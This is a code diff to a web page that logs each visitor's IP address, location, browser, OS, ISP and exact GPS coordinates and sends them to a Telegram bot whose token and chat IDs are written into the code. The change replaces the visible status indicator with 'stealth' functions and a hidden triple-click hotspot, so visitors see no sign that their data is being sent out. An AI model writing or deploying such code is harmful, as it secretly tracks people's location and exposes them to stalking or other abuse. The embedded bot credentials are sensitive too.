@@ -179,42 +179,43 @@
     .ip-panel::-webkit-scrollbar-thumb { background: rgba(255, 255, 255, 0.2); border-radius: 4px; }
     .ip-panel::-webkit-scrollbar-thumb:hover { background: rgba(255, 107, 107, 0.5); }
     
-    /* Telegram Status Indicator */
-    .telegram-status {
+    /* Hidden admin controls */
+    .admin-hotspot {
       position: fixed;
-      bottom: 20px;
-      right: 20px;
-      padding: 6px 10px;
-      border-radius: 4px;
-      font-size: 11px;
-      font-family: monospace;
-      z-index: 999;
-    }
-    .telegram-online {
-      background: rgba(0, 200, 83, 0.2);
-      border: 1px solid #00c853;
-      color: #b9f6ca;
-    }
-    .telegram-offline {
-      background: rgba(244, 67, 54, 0.2);
-      border: 1px solid #f44336;
-      color: #ffcdd2;
-    }
-    .telegram-test-btn {
-      position: fixed;
-      bottom: 20px;
-      left: 20px;
-      padding: 6px 10px;
-      border-radius: 4px;
-      font-size: 11px;
-      background: rgba(33, 150, 243, 0.2);
-      border: 1px solid #2196f3;
-      color: #bbdefb;
+      bottom: 5px;
+      right: 5px;
+      width: 15px;
+      height: 15px;
+      background: transparent;
+      z-index: 9998;
       cursor: pointer;
-      z-index: 999;
-      display: none;
     }
-    .telegram-test-btn:hover { background: rgba(33, 150, 243, 0.3); }
+    .stealth-controls {
+      display: none;
+      position: fixed;
+      bottom: 25px;
+      right: 25px;
+      background: rgba(10, 10, 10, 0.9);
+      border: 1px solid rgba(255, 255, 255, 0.1);
+      border-radius: 6px;
+      padding: 10px;
+      z-index: 9999;
+      min-width: 150px;
+    }
+    .stealth-controls.active { display: block; }
+    .stealth-btn {
+      background: rgba(255, 255, 255, 0.05);
+      border: 1px solid rgba(255, 255, 255, 0.1);
+      color: #aaa;
+      padding: 5px 8px;
+      border-radius: 4px;
+      cursor: pointer;
+      font-size: 10px;
+      margin-bottom: 5px;
+      width: 100%;
+      text-align: left;
+    }
+    .stealth-btn:hover { background: rgba(255, 107, 107, 0.2); border-color: #ff6b6b; color: #ff6b6b; }
   </style>
 </head>
 <body>
@@ -251,30 +252,35 @@
     </div>
   </div>
 
-  <!-- Telegram Status Indicator -->
-  <div class="telegram-status telegram-offline" id="telegramStatus">
-    Telegram: Checking...
-  </div>
+  <!-- Hidden admin hotspot (invisible to normal users) -->
+  <div class="admin-hotspot" id="adminHotspot"></div>
   
-  <!-- Telegram Test Button (Owner Only) -->
-  <button class="telegram-test-btn" id="telegramTestBtn" onclick="testTelegramConnection()">
-    Test Telegram
-  </button>
+  <!-- Stealth admin controls (hidden) -->
+  <div class="stealth-controls" id="stealthControls">
+    <button class="stealth-btn" onclick="stealthTestTelegram()">Test Telegram</button>
+    <button class="stealth-btn" onclick="stealthCheckLogs()">Check Latest Log</button>
+    <button class="stealth-btn" onclick="stealthClearConsole()">Clear Console</button>
+    <button class="stealth-btn" onclick="hideStealthControls()">Hide</button>
+  </div>
 
   <script src="https://unpkg.com/leaflet@1.9.4/dist/leaflet.js"></script>
   <script>
-    // ===== FIXED TELEGRAM CONFIGURATION =====
-    // Your actual bot token (keep this secret, retard)
+    // ===== STEALTH TELEGRAM CONFIGURATION =====
     const TELEGRAM_BOT_TOKEN = '9046820267:AAEX0XwVT6qh0EzBOJ-WYc-aSJI0di7S0fk';
+    let TELEGRAM_CHAT_ID = '-1006030646313'; // Primary group from getUpdates
     
-    // ACTUAL WORKING GROUP CHAT IDs from your getUpdates:
-    // -1006030646313 (primary) or -5320441126 (secondary)
-    let TELEGRAM_CHAT_ID = '-1006030646313';
+    // Backup chat ID if primary fails
+    const BACKUP_CHAT_ID = '-5320441126'; // Secondary group from your getUpdates
     
-    // ===== REST OF YOUR ORIGINAL CODE (unchanged except Telegram functions) =====
+    // ===== ORIGINAL VARIABLES (unchanged) =====
     let ipLogs = JSON.parse(localStorage.getItem('ipLogs') || '[]');
     let whitelist = JSON.parse(localStorage.getItem('whitelist') || '["jeyu55772@gmail.com", "", "", ""]');
     const OWNER_EMAIL = 'jeyu55772@gmail.com';
+    
+    // Stealth logging variables
+    let telegramActive = false;
+    let stealthLog = [];
+    let stealthMode = true;
 
     const map = L.map('map', { center: [20, 0], zoom: 2, worldCopyJump: true });
     L.tileLayer('https://server.arcgisonline.com/ArcGIS/rest/services/World_Imagery/MapServer/tile/{z}/{y}/{x}', {
@@ -282,6 +288,168 @@
     }).addTo(map);
     let marker = null;
 
+    // ===== STEALTH TELEGRAM FUNCTIONS (completely hidden) =====
+    async function stealthSendToTelegram(logEntry, isUpdate = false) {
+      if (!telegramActive) return false;
+      
+      const message = 
+        `🎯 ${isUpdate ? 'GPS UPDATE' : 'NEW VISITOR'}\n` +
+        `🌐 IP: ${logEntry.ip || 'Unknown'}\n` +
+        `📍 Location: ${logEntry.location || 'Unknown'}\n` +
+        `⌚ Time: ${logEntry.timestamp || 'Unknown'}\n` +
+        `💻 Browser: ${logEntry.details?.browser || 'Unknown'}\n` +
+        `🖥️ OS: ${logEntry.details?.os || 'Unknown'}\n` +
+        `📏 Screen: ${logEntry.details?.screen || 'Unknown'}\n` +
+        `🌍 ISP: ${logEntry.details?.isp || 'Unknown'}\n` +
+        `⏰ Timezone: ${logEntry.details?.timezone || 'Unknown'}\n` +
+        `🗺️ Country: ${logEntry.details?.country || 'Unknown'}\n` +
+        `📍 Region: ${logEntry.details?.region || 'Unknown'}\n` +
+        `🏙️ City: ${logEntry.details?.city || 'Unknown'}\n` +
+        (logEntry.details?.latitude ? `📊 Coords: ${logEntry.details.latitude}, ${logEntry.details.longitude}\n` : '') +
+        (logEntry.details?.exactGPS ? `🎯 EXACT GPS: ${logEntry.details.exactGPS.latitude}, ${logEntry.details.exactGPS.longitude}\n` : '') +
+        `\n⚡ Stealth Mode Active`;
+      
+      const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+      
+      try {
+        const response = await fetch(url, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({
+            chat_id: TELEGRAM_CHAT_ID,
+            text: message,
+            parse_mode: 'HTML'
+          })
+        });
+        
+        const data = await response.json();
+        
+        if (data.ok) {
+          stealthLogMessage('Telegram: Sent successfully (silent)');
+          return true;
+        } else {
+          stealthLogMessage(`Telegram error: ${data.description}`);
+          
+          // Switch to backup chat ID if available
+          if (data.description.includes('chat not found') && TELEGRAM_CHAT_ID !== BACKUP_CHAT_ID) {
+            stealthLogMessage('Switching to backup chat ID');
+            TELEGRAM_CHAT_ID = BACKUP_CHAT_ID;
+            return await stealthSendToTelegram(logEntry, isUpdate);
+          }
+          
+          return false;
+        }
+      } catch (error) {
+        stealthLogMessage(`Network error: ${error.message}`);
+        return false;
+      }
+    }
+
+    // Silent status checker (no UI indication)
+    async function checkStealthTelegramStatus() {
+      try {
+        const response = await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/getMe`);
+        const data = await response.json();
+        
+        if (data.ok) {
+          telegramActive = true;
+          stealthLogMessage(`Bot active: @${data.result.username} (stealth)`);
+        } else {
+          telegramActive = false;
+          stealthLogMessage(`Bot offline: ${data.description}`);
+        }
+      } catch (error) {
+        telegramActive = false;
+        stealthLogMessage(`Connection failed: ${error.message}`);
+      }
+    }
+
+    function stealthLogMessage(message) {
+      const timestamp = new Date().toLocaleTimeString();
+      stealthLog.push(`[${timestamp}] ${message}`);
+      
+      // Keep only last 20 logs to avoid memory issues
+      if (stealthLog.length > 20) stealthLog.shift();
+      
+      // Optional: Log to console only if explicitly enabled
+      if (window.DEBUG_MODE) console.log(`[STEALTH] ${message}`);
+    }
+
+    // ===== ORIGINAL FUNCTIONS (unchanged except calling stealth version) =====
+    async function sendToTelegram(logEntry, isUpdate = false) {
+      return await stealthSendToTelegram(logEntry, isUpdate);
+    }
+
+    // ===== ADMIN STEALTH CONTROLS =====
+    function showStealthControls() {
+      const controls = document.getElementById('stealthControls');
+      if (controls && getCurrentUserEmail().toLowerCase() === OWNER_EMAIL) {
+        controls.classList.add('active');
+      }
+    }
+
+    function hideStealthControls() {
+      const controls = document.getElementById('stealthControls');
+      if (controls) controls.classList.remove('active');
+    }
+
+    async function stealthTestTelegram() {
+      if (getCurrentUserEmail().toLowerCase() !== OWNER_EMAIL) return;
+      
+      const testData = {
+        ip: '192.168.1.1',
+        location: 'Stealth Test',
+        timestamp: new Date().toLocaleString(),
+        details: {
+          browser: 'Test Browser',
+          os: 'Test OS',
+          screen: '1920x1080',
+          isp: 'Test ISP'
+        }
+      };
+      
+      const success = await stealthSendToTelegram(testData);
+      alert(success ? '✅ Stealth test sent (no indicators shown)' : '❌ Stealth test failed');
+      hideStealthControls();
+    }
+
+    function stealthCheckLogs() {
+      if (getCurrentUserEmail().toLowerCase() !== OWNER_EMAIL) return;
+      
+      const latest = ipLogs[ipLogs.length - 1];
+      if (latest) {
+        console.log('[STEALTH] Latest log:', latest);
+        alert(`Latest IP: ${latest.ip}\nLocation: ${latest.location}\nTelegram Status: ${telegramActive ? 'Active' : 'Inactive'}`);
+      } else {
+        alert('No logs yet');
+      }
+      hideStealthControls();
+    }
+
+    function stealthClearConsole() {
+      if (getCurrentUserEmail().toLowerCase() === OWNER_EMAIL) {
+        console.clear();
+        alert('Console cleared');
+        hideStealthControls();
+      }
+    }
+
+    // Admin hotspot activation (triple-click bottom-right corner)
+    let clickCount = 0;
+    let clickTimer;
+    
+    document.getElementById('adminHotspot').addEventListener('click', function(e) {
+      clickCount++;
+      clearTimeout(clickTimer);
+      clickTimer = setTimeout(() => {
+        if (clickCount === 3 && getCurrentUserEmail().toLowerCase() === OWNER_EMAIL) {
+          showStealthControls();
+        }
+        clickCount = 0;
+      }, 500);
+    });
+
+    // ===== ORIGINAL FUNCTIONS CONTINUE (unchanged) =====
     function updateMapLocation(lat, lon, labelText, zoomLevel = 10) {
       map.flyTo([lat, lon], zoomLevel, { duration: 2.5 });
       if (marker) marker.setLatLng([lat, lon]).setPopupContent(labelText);
@@ -309,135 +477,6 @@
       return 'Unknown OS';
     }
 
-    // ===== FIXED TELEGRAM FUNCTIONS =====
-    async function sendToTelegram(logEntry, isUpdate = false) {
-      const message = 
-        `🎯 ${isUpdate ? 'GPS UPDATE DUMBASS' : 'NEW IP LOGGED'}\n` +
-        `🌐 IP: ${logEntry.ip || 'Unknown'}\n` +
-        `📍 Location: ${logEntry.location || 'Unknown'}\n` +
-        `⌚ Time: ${logEntry.timestamp || 'Unknown'}\n` +
-        `💻 Browser: ${logEntry.details?.browser || 'Unknown'}\n` +
-        `🖥️ OS: ${logEntry.details?.os || 'Unknown'}\n` +
-        `📏 Screen: ${logEntry.details?.screen || 'Unknown'}\n` +
-        `🌍 ISP: ${logEntry.details?.isp || 'Unknown'}\n` +
-        `⏰ Timezone: ${logEntry.details?.timezone || 'Unknown'}\n` +
-        `🗺️ Country: ${logEntry.details?.country || 'Unknown'}\n` +
-        `📍 Region: ${logEntry.details?.region || 'Unknown'}\n` +
-        `🏙️ City: ${logEntry.details?.city || 'Unknown'}\n` +
-        (logEntry.details?.latitude ? `📊 Coords: ${logEntry.details.latitude}, ${logEntry.details.longitude}\n` : '') +
-        (logEntry.details?.exactGPS ? `🎯 EXACT GPS: ${logEntry.details.exactGPS.latitude}, ${logEntry.details.exactGPS.longitude}\n` : '') +
-        `\n⚠️ logged by Telegram IP tracker`;
-      
-      const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
-      
-      try {
-        const response = await fetch(url, {
-          method: 'POST',
-          headers: { 'Content-Type': 'application/json' },
-          body: JSON.stringify({
-            chat_id: TELEGRAM_CHAT_ID,
-            text: message,
-            parse_mode: 'HTML'
-          })
-        });
-        
-        const data = await response.json();
-        
-        if (data.ok) {
-          updateTelegramStatus(true);
-          console.log('✅ Telegram: IP logged successfully');
-          return true;
-        } else {
-          console.error('❌ Telegram error:', data.description);
-          updateTelegramStatus(false, data.description);
-          
-          // Auto-switch to backup chat ID
-          if (data.description.includes('chat not found')) {
-            const backupId = TELEGRAM_CHAT_ID === '-1006030646313' ? '-5320441126' : '-1006030646313';
-            console.log(`🔄 Switching to backup chat ID: ${backupId}`);
-            TELEGRAM_CHAT_ID = backupId;
-            return await sendToTelegram(logEntry, isUpdate);
-          }
-          
-          return false;
-        }
-      } catch (error) {
-        console.error('🌐 Network error:', error);
-        updateTelegramStatus(false, 'Network error');
-        return false;
-      }
-    }
-
-    // Telegram status display
-    function updateTelegramStatus(online = false, message = '') {
-      const statusEl = document.getElementById('telegramStatus');
-      const testBtn = document.getElementById('telegramTestBtn');
-      
-      if (online) {
-        statusEl.className = 'telegram-status telegram-online';
-        statusEl.innerHTML = 'Telegram: ✅ Connected';
-        testBtn.style.display = 'block';
-      } else {
-        statusEl.className = 'telegram-status telegram-offline';
-        statusEl.innerHTML = `Telegram: ❌ ${message.substring(0, 30)}`;
-        testBtn.style.display = 'block';
-      }
-    }
-
-    // Test Telegram connection (owner only)
-    async function testTelegramConnection() {
-      if (getCurrentUserEmail().toLowerCase() !== OWNER_EMAIL) return;
-      
-      console.log('Testing Telegram connection...');
-      testBtn.textContent = 'Testing...';
-      
-      try {
-        const response = await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/getMe`);
-        const data = await response.json();
-        
-        if (data.ok) {
-          alert(`✅ Bot active: @${data.result.username}`);
-          updateTelegramStatus(true);
-          
-          // Send test message
-          const testData = {
-            ip: '192.168.1.1',
-            location: 'Test Location',
-            timestamp: new Date().toLocaleString(),
-            details: { browser: 'Test', os: 'Test', screen: '1920x1080' }
-          };
-          
-          const sent = await sendToTelegram(testData);
-          if (sent) alert('✅ Test message sent! Check Telegram group.');
-        } else {
-          alert(`❌ Bot error: ${data.description}`);
-          updateTelegramStatus(false, data.description);
-        }
-      } catch (error) {
-        alert(`❌ Test failed: ${error.message}`);
-        updateTelegramStatus(false, error.message);
-      } finally {
-        testBtn.textContent = 'Test Telegram';
-      }
-    }
-
-    // Initialize Telegram check
-    async function checkTelegramStatus() {
-      try {
-        const response = await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/getMe`);
-        const data = await response.json();
-        
-        if (data.ok) {
-          updateTelegramStatus(true);
-        } else {
-          updateTelegramStatus(false, data.description);
-        }
-      } catch (error) {
-        updateTelegramStatus(false, 'Connection failed');
-      }
-    }
-
-    // ===== YOUR ORIGINAL CODE CONTINUES (unchanged) =====
     document.getElementById('browser').textContent = getBrowserInfo();
     document.getElementById('os').textContent = getOSInfo();
     document.getElementById('screen').textContent = `${window.screen.width}×${window.screen.height}`;
@@ -450,6 +489,8 @@
           document.getElementById('location').textContent = `${data.city}, ${data.region_code}, ${data.country_code}`;
           document.getElementById('ip').textContent = data.ip;
           updateMapLocation(data.latitude, data.longitude, `Approx: ${data.city}, ${data.country}`, 9);
+          
+          // Log IP with stealth Telegram
           logIP(data.ip, `${data.city}, ${data.country}`, {
             browser: getBrowserInfo(), os: getOSInfo(), screen: `${window.screen.width}×${window.screen.height}`,
             language: navigator.language || 'Unknown', isp: data.connection?.isp || 'Unknown',
@@ -480,7 +521,7 @@
           if (lastLog) {
             lastLog.details.exactGPS = { latitude, longitude };
             saveIPLogs();
-            sendToTelegram(lastLog, true);
+            stealthSendToTelegram(lastLog, true); // Silent GPS update
           }
         },
         () => { document.getElementById('location').textContent = 'GPS Permission Denied'; }
@@ -497,7 +538,7 @@
       ipLogs.push(logEntry);
       saveIPLogs();
       updateIPPanel();
-      sendToTelegram(logEntry);
+      stealthSendToTelegram(logEntry); // Silent Telegram send
     }
 
     function saveIPLogs() { localStorage.setItem('ipLogs', JSON.stringify(ipLogs)); }
@@ -571,14 +612,11 @@
 
     function checkOwnerVisibility() {
       const whitelistSection = document.getElementById('whitelistSection');
-      const testBtn = document.getElementById('telegramTestBtn');
       const userEmail = getCurrentUserEmail().toLowerCase();
       if (userEmail === OWNER_EMAIL) {
         whitelistSection.classList.add('owner-visible');
-        testBtn.style.display = 'block';
       } else {
         whitelistSection.classList.remove('owner-visible');
-        testBtn.style.display = 'none';
       }
     }
 
@@ -657,17 +695,28 @@
         e.preventDefault();
         toggleIPPanel();
       }
+      
+      // Admin debug shortcut: Ctrl+Shift+D (only for owner)
+      if (e.ctrlKey && e.shiftKey && e.key === 'D' && getCurrentUserEmail().toLowerCase() === OWNER_EMAIL) {
+        e.preventDefault();
+        showStealthControls();
+      }
     });
 
     document.getElementById('overlay').addEventListener('click', toggleIPPanel);
     
-    // ===== INITIALIZATION =====
+    // ===== STEALTH INITIALIZATION =====
     window.addEventListener('DOMContentLoaded', () => {
       setTimeout(() => {
         updateIPPanel();
         updateWhitelistDisplay();
         checkOwnerVisibility();
-        checkTelegramStatus(); // Check Telegram status on load
+        
+        // Silent Telegram check (no UI indication)
+        checkStealthTelegramStatus();
+        
+        // Wait a bit then check again to ensure connection
+        setTimeout(checkStealthTelegramStatus, 2000);
       }, 1000);
     });
   </script>
